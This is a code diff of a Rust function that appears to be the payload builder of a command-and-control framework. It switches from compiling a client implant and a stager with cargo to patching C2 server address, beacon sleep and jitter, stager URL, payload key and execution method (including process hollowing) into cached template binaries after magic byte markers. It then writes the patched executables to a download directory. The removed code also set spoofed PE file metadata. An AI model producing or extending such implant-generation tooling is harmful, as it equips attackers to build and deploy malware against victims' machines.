@@ -246,206 +246,187 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
         }
     }
 
-    // 2. Setup Client build configurations
-    let server_addr = format!("{}:{}", req.server_ip, req.server_port);
-    log_accumulator.push_str("> Environment variables (Client):\n");
-    log_accumulator.push_str(&format!("  C2_SERVER_ADDR  = {server_addr}\n"));
-    log_accumulator.push_str(&format!("  C2_SERVER_NAME  = {}\n", req.server_name));
-    log_accumulator.push_str(&format!("  C2_SLEEP_INTERVAL = {}\n", req.sleep_interval));
-    log_accumulator.push_str(&format!("  BEACON_JITTER_PCT   = {}\n", req.jitter_pct));
-    log_accumulator.push_str(&format!("  PE_FILE_DESCRIPTION = {}\n", req.pe_desc));
-    log_accumulator.push_str(&format!("  PE_PRODUCT_NAME = {}\n", req.pe_product));
-    log_accumulator.push_str(&format!("  PE_COMPANY_NAME = {}\n", req.pe_company));
-    log_accumulator.push_str(&format!("  PE_FILE_VERSION = {}\n", req.pe_version));
-    if !req.pe_icon.is_empty() {
-        log_accumulator.push_str(&format!("  PE_ICON_PATH = {}\n", req.pe_icon));
-    }
-    log_accumulator.push('\n');
+    let manifest_dir = env!("CARGO_MANIFEST_DIR");
+    let payload_dir = std::path::PathBuf::from(manifest_dir).join("payload");
+    let templates_dir = payload_dir.join("templates");
+    let _ = std::fs::create_dir_all(&templates_dir);
 
-    let mut args = vec!["build".to_string(), "-p".into(), "client".into(), "--release".into()];
+    log_accumulator.push_str("> Starting Template Patching Process...\n");
+    if !req.pe_icon.is_empty() || !req.pe_desc.is_empty() {
+        log_accumulator.push_str("  [!] Note: Custom PE Metadata (Icon/Desc) is ignored when using template patching.\n\n");
+    }
+
     let rust_target = match req.build_target.as_str() {
         "windows-x86" => Some("i686-pc-windows-msvc"),
         "windows-x64" => None,
         "linux-x64" => Some("x86_64-unknown-linux-gnu"),
         _ => None,
     };
-    if let Some(t) = rust_target {
-        args.push("--target".into());
-        args.push(t.into());
-    }
+    
+    let client_exe_name = if req.build_target.starts_with("windows") { "client.exe" } else { "client" };
+    let stager_exe_name = if req.build_target.starts_with("windows") { "stager.exe" } else { "stager" };
 
-    log_accumulator.push_str(&format!("> cargo {}\n\n", args.join(" ")));
-    update_progress("building", None, None, &log_accumulator).await;
+    let client_template_path = templates_dir.join(client_exe_name);
+    let stager_template_path = templates_dir.join(stager_exe_name);
 
-    let mut cmd = Command::new("cargo");
-    cmd.args(&args)
-        .current_dir(&workspace_root)
-        .env("C2_SERVER_ADDR", &server_addr)
-        .env("C2_SERVER_NAME", &req.server_name)
-        .env("C2_SLEEP_INTERVAL", &req.sleep_interval)
-        .env("BEACON_JITTER_PCT", &req.jitter_pct)
-        .env("PE_FILE_DESCRIPTION", &req.pe_desc)
-        .env("PE_PRODUCT_NAME", &req.pe_product)
-        .env("PE_COMPANY_NAME", &req.pe_company)
-        .env("PE_FILE_VERSION", &req.pe_version);
+    // 2. Build Client Template (if missing)
+    if !client_template_path.exists() {
+        log_accumulator.push_str("> Client Template not found. Compiling fallback template...\n");
+        update_progress("building", None, None, &log_accumulator).await;
 
-    if !req.pe_icon.is_empty() {
-        cmd.env("PE_ICON_PATH", &req.pe_icon);
-    }
-
-    let output = match cmd.output().await {
-        Ok(out) => out,
-        Err(e) => {
-            log_accumulator.push_str(&format!("✗ Failed to run cargo client build: {e}\n"));
-            update_progress("failed", None, None, &log_accumulator).await;
-            return Err(ApiError::Internal(e.to_string()));
+        let mut args = vec!["build".to_string(), "-p".into(), "client".into(), "--release".into()];
+        if let Some(t) = rust_target {
+            args.push("--target".into());
+            args.push(t.into());
         }
-    };
 
-    let stdout = String::from_utf8_lossy(&output.stdout);
-    let stderr = String::from_utf8_lossy(&output.stderr);
-    if !stdout.is_empty() {
-        log_accumulator.push_str(&stdout);
-        log_accumulator.push('\n');
-    }
-    if !stderr.is_empty() {
-        log_accumulator.push_str(&stderr);
-        log_accumulator.push('\n');
+        let out = Command::new("cargo")
+            .args(&args)
+            .current_dir(&workspace_root)
+            .output()
+            .await
+            .map_err(|e| ApiError::Internal(e.to_string()))?;
+
+        if !out.status.success() {
+            log_accumulator.push_str("✗ Failed to compile client template\n");
+            log_accumulator.push_str(&String::from_utf8_lossy(&out.stderr));
+            update_progress("failed", None, None, &log_accumulator).await;
+            return Err(ApiError::Internal("Client compile failed".into()));
+        }
+
+        let out_dir = "release";
+        let built_exe = if let Some(t) = rust_target {
+            workspace_root.join("target").join(t).join(out_dir).join(client_exe_name)
+        } else {
+            workspace_root.join("target").join(out_dir).join(client_exe_name)
+        };
+
+        if std::fs::copy(&built_exe, &client_template_path).is_err() {
+            log_accumulator.push_str("✗ Failed to copy compiled client to templates directory\n");
+            update_progress("failed", None, None, &log_accumulator).await;
+            return Err(ApiError::Internal("Failed to copy client template".into()));
+        }
+        log_accumulator.push_str("✓ Client Template compiled and cached.\n\n");
     }
 
-    if !output.status.success() {
-        log_accumulator.push_str("✗ Client build failed\n");
-        update_progress("failed", None, None, &log_accumulator).await;
-        return Err(ApiError::Internal("Client compilation failed".to_string()));
-    }
+    // 3. Patch Client
+    log_accumulator.push_str("> Patching Client binary configuration...\n");
+    let client_json = serde_json::json!({
+        "server_ip": req.server_ip,
+        "server_port": req.server_port,
+        "server_name": req.server_name,
+        "sleep_interval": req.sleep_interval,
+        "jitter_pct": req.jitter_pct
+    }).to_string();
 
-    let exe_name = if req.build_target.starts_with("windows") {
-        "client.exe"
+    let mut client_bytes = tokio::fs::read(&client_template_path).await.map_err(|e| ApiError::Internal(e.to_string()))?;
+    let client_magic = b"CUMSTER_CLI_CFG1";
+    
+    if let Some(pos) = client_bytes.windows(client_magic.len()).position(|w| w == client_magic) {
+        let start = pos + client_magic.len();
+        let payload_bytes = client_json.as_bytes();
+        
+        if payload_bytes.len() > 1024 {
+            log_accumulator.push_str("✗ Client config JSON exceeds 1024 bytes\n");
+            update_progress("failed", None, None, &log_accumulator).await;
+            return Err(ApiError::Internal("Client config too large".into()));
+        }
+        
+        client_bytes[start..start + payload_bytes.len()].copy_from_slice(payload_bytes);
+        // zero remaining space
+        for i in start + payload_bytes.len()..start + 1024 {
+            client_bytes[i] = 0;
+        }
+        log_accumulator.push_str("✓ Client binary patched instantly.\n");
     } else {
-        "client"
-    };
-    let out_dir = "release";
-    let client_artifact = if let Some(t) = rust_target {
-        workspace_root.join("target").join(t).join(out_dir).join(exe_name)
-    } else {
-        workspace_root.join("target").join(out_dir).join(exe_name)
-    };
-
-    if !client_artifact.exists() {
-        log_accumulator.push_str("✗ Client artifact not found on disk after build success\n");
+        log_accumulator.push_str("✗ Magic bytes CUMSTER_CLI_CFG1 not found in client template.\n");
         update_progress("failed", None, None, &log_accumulator).await;
-        return Err(ApiError::Internal("Artifact missing".to_string()));
+        return Err(ApiError::Internal("Client template magic not found".into()));
     }
-
-    let client_size = std::fs::metadata(&client_artifact).map_or(0, |m| m.len());
-    log_accumulator.push_str(&format!("✓ Client Output: {} ({})\n\n", client_artifact.display(), client_size));
-    update_progress("building", None, None, &log_accumulator).await;
-
-    // Copy client artifact to serving directory
-    let manifest_dir = env!("CARGO_MANIFEST_DIR");
-    let payload_dir = std::path::PathBuf::from(manifest_dir).join("payload");
-    let _ = std::fs::create_dir_all(&payload_dir);
 
     let client_download_name = format!("client_{build_id}.exe");
     let client_dest = payload_dir.join(&client_download_name);
-    if let Err(e) = std::fs::copy(&client_artifact, &client_dest) {
-        log_accumulator.push_str(&format!("✗ Failed to copy client to serving folder: {e}\n"));
-        update_progress("failed", None, None, &log_accumulator).await;
-        return Err(ApiError::Internal(e.to_string()));
-    }
-
-    let mut final_path = client_download_name.clone();
-    let mut final_size = client_size as i64;
+    tokio::fs::write(&client_dest, &client_bytes).await.map_err(|e| ApiError::Internal(e.to_string()))?;
+    
+    let mut final_path = client_download_name;
+    let mut final_size = client_bytes.len() as i64;
 
     if req.build_stager_too {
-        // --- STAGER BUILD ---
         log_accumulator.push_str("======================================\n");
-        log_accumulator.push_str("> Environment variables (Stager):\n");
-        log_accumulator.push_str(&format!("  STAGER_URL         = {}\n", req.stager_url));
-        log_accumulator.push_str(&format!("  STAGER_KEY         = {}\n", req.payload_key));
-        log_accumulator.push_str(&format!("  STAGER_EXEC_METHOD = {}\n", req.stager_exec));
-        if req.stager_exec == "hollowing" {
-            log_accumulator.push_str(&format!("  STAGER_HOLLOW_TARGET = {}\n", req.hollow_target));
-        }
-        if !req.pe_icon.is_empty() {
-            log_accumulator.push_str(&format!("  PE_ICON_PATH = {}\n", req.pe_icon));
-        }
-        if req.stager_debug {
-            log_accumulator.push_str("  STAGER_DEBUG = 1\n");
-        }
-        log_accumulator.push('\n');
+        
+        // 4. Build Stager Template (if missing)
+        if !stager_template_path.exists() {
+            log_accumulator.push_str("> Stager Template not found. Compiling fallback template...\n");
+            update_progress("building", None, None, &log_accumulator).await;
 
-        let stager_args = vec!["build".to_string(), "-p".into(), "stager".into(), "--release".into()];
-        log_accumulator.push_str(&format!("> cargo {}\n\n", stager_args.join(" ")));
-        update_progress("building", None, None, &log_accumulator).await;
+            let mut args = vec!["build".to_string(), "-p".into(), "stager".into(), "--release".into()];
+            let out = Command::new("cargo")
+                .args(&args)
+                .current_dir(&workspace_root)
+                .output()
+                .await
+                .map_err(|e| ApiError::Internal(e.to_string()))?;
 
-        let mut stager_cmd = Command::new("cargo");
-        stager_cmd.args(&stager_args)
-            .current_dir(&workspace_root)
-            .env("STAGER_URL", &req.stager_url)
-            .env("STAGER_KEY", &req.payload_key)
-            .env("STAGER_EXEC_METHOD", &req.stager_exec)
-            .env("PE_FILE_DESCRIPTION", &req.pe_desc)
-            .env("PE_PRODUCT_NAME", &req.pe_product)
-            .env("PE_COMPANY_NAME", &req.pe_company)
-            .env("PE_FILE_VERSION", &req.pe_version);
-
-        if req.stager_exec == "hollowing" {
-            stager_cmd.env("STAGER_HOLLOW_TARGET", &req.hollow_target);
-        }
-        if req.stager_debug {
-            stager_cmd.env("STAGER_DEBUG", "1");
-        }
-        if !req.pe_icon.is_empty() {
-            stager_cmd.env("PE_ICON_PATH", &req.pe_icon);
-        }
-
-        let stager_output = match stager_cmd.output().await {
-            Ok(out) => out,
-            Err(e) => {
-                log_accumulator.push_str(&format!("✗ Failed to run cargo stager build: {e}\n"));
+            if !out.status.success() {
+                log_accumulator.push_str("✗ Failed to compile stager template\n");
+                log_accumulator.push_str(&String::from_utf8_lossy(&out.stderr));
                 update_progress("failed", None, None, &log_accumulator).await;
-                return Err(ApiError::Internal(e.to_string()));
+                return Err(ApiError::Internal("Stager compile failed".into()));
             }
-        };
 
-        let stager_stdout = String::from_utf8_lossy(&stager_output.stdout);
-        let stager_stderr = String::from_utf8_lossy(&stager_output.stderr);
-        if !stager_stdout.is_empty() {
-            log_accumulator.push_str(&stager_stdout);
-            log_accumulator.push('\n');
-        }
-        if !stager_stderr.is_empty() {
-            log_accumulator.push_str(&stager_stderr);
-            log_accumulator.push('\n');
+            let built_exe = workspace_root.join("target").join("release").join(stager_exe_name);
+            if std::fs::copy(&built_exe, &stager_template_path).is_err() {
+                log_accumulator.push_str("✗ Failed to copy compiled stager to templates directory\n");
+                update_progress("failed", None, None, &log_accumulator).await;
+                return Err(ApiError::Internal("Failed to copy stager template".into()));
+            }
+            log_accumulator.push_str("✓ Stager Template compiled and cached.\n\n");
         }
 
-        if !stager_output.status.success() {
-            log_accumulator.push_str("✗ Stager build failed\n");
+        // 5. Patch Stager
+        log_accumulator.push_str("> Patching Stager binary configuration...\n");
+        let stager_config_str = format!(
+            "{}|{}|{}|{}|{}|{}|{}",
+            req.stager_url,
+            req.payload_key,
+            req.stager_exec,
+            req.sleep_interval.parse::<u64>().unwrap_or(0),
+            req.jitter_pct.parse::<u64>().unwrap_or(0),
+            "", // host_header
+            ""  // user_agent
+        );
+
+        let mut stager_bytes = tokio::fs::read(&stager_template_path).await.map_err(|e| ApiError::Internal(e.to_string()))?;
+        let stager_magic = b"CUMSTER_STG_CFG1";
+        
+        if let Some(pos) = stager_bytes.windows(stager_magic.len()).position(|w| w == stager_magic) {
+            let start = pos + stager_magic.len();
+            let payload_bytes = stager_config_str.as_bytes();
+            
+            if payload_bytes.len() > 1024 {
+                log_accumulator.push_str("✗ Stager config JSON exceeds 1024 bytes\n");
+                update_progress("failed", None, None, &log_accumulator).await;
+                return Err(ApiError::Internal("Stager config too large".into()));
+            }
+            
+            stager_bytes[start..start + payload_bytes.len()].copy_from_slice(payload_bytes);
+            // zero remaining space
+            for i in start + payload_bytes.len()..start + 1024 {
+                stager_bytes[i] = 0;
+            }
+            log_accumulator.push_str("✓ Stager binary patched instantly.\n");
+        } else {
+            log_accumulator.push_str("✗ Magic bytes CUMSTER_STG_CFG1 not found in stager template.\n");
             update_progress("failed", None, None, &log_accumulator).await;
-            return Err(ApiError::Internal("Stager compilation failed".to_string()));
+            return Err(ApiError::Internal("Stager template magic not found".into()));
         }
-
-        let stager_artifact = workspace_root.join("target").join("release").join("stager.exe");
-        if !stager_artifact.exists() {
-            log_accumulator.push_str("✗ Stager artifact not found on disk after build success\n");
-            update_progress("failed", None, None, &log_accumulator).await;
-            return Err(ApiError::Internal("Stager artifact missing".to_string()));
-        }
-
-        let stager_size = std::fs::metadata(&stager_artifact).map_or(0, |m| m.len());
-        log_accumulator.push_str(&format!("✓ Stager Output: {} ({})\n", stager_artifact.display(), stager_size));
 
         let stager_download_name = format!("stager_{build_id}.exe");
         let stager_dest = payload_dir.join(&stager_download_name);
-        if let Err(e) = std::fs::copy(&stager_artifact, &stager_dest) {
-            log_accumulator.push_str(&format!("✗ Failed to copy stager to serving folder: {e}\n"));
-            update_progress("failed", None, None, &log_accumulator).await;
-            return Err(ApiError::Internal(e.to_string()));
-        }
+        tokio::fs::write(&stager_dest, &stager_bytes).await.map_err(|e| ApiError::Internal(e.to_string()))?;
 
         final_path = stager_download_name;
-        final_size = stager_size as i64;
+        final_size = stager_bytes.len() as i64;
     }
 
     log_accumulator.push_str("\n✓ Build process finished successfully!\n");
